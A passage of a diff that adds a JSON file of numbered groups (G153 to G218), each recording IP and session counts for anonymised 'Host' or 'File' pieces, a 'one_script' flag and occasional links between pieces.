+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 7,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G153",
+   "ips": 2,
+   "sessions": 6,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 6,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G154",
+   "ips": 2,
+   "sessions": 6,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 6,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G155",
+   "ips": 2,
+   "sessions": 5,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 5,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G156",
+   "ips": 2,
+   "sessions": 5,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 5,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G157",
+   "ips": 2,
+   "sessions": 5,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 5,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G158",
+   "ips": 2,
+   "sessions": 5,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 5,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G159",
+   "ips": 2,
+   "sessions": 5,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 5,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G160",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G161",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G162",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G163",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G164",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "File 1",
+     "kind": "file",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G165",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G166",
+   "ips": 2,
+   "sessions": 4,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 4,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G167",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G168",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G169",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G170",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G171",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G172",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G173",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G174",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G175",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G176",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "File 1",
+     "kind": "file",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    },
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": [
+    {
+     "a": "File 1",
+     "b": "Host 1",
+     "shared_ips": 2,
+     "smaller_ips": 2
+    }
+   ]
+  },
+  {
+   "id": "G177",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G178",
+   "ips": 2,
+   "sessions": 3,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 3,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G179",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G180",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G181",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G182",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G183",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G184",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G185",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G186",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G187",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G188",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G189",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G190",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G191",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G192",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G193",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G194",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G195",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G196",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G197",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G198",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G199",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G200",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G201",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G202",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G203",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G204",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G205",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G206",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G207",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G208",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G209",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G210",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G211",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G212",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G213",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G214",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G215",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G216",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G217",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": false
+    }
+   ],
+   "links": []
+  },
+  {
+   "id": "G218",
+   "ips": 2,
+   "sessions": 2,
+   "pieces": [
+    {
+     "name": "Host 1",
+     "kind": "host",
+     "ips": 2,
+     "sessions": 2,
+     "one_script": true
+    }
+   ],
+   "links": []
+  }
+ ]
+}
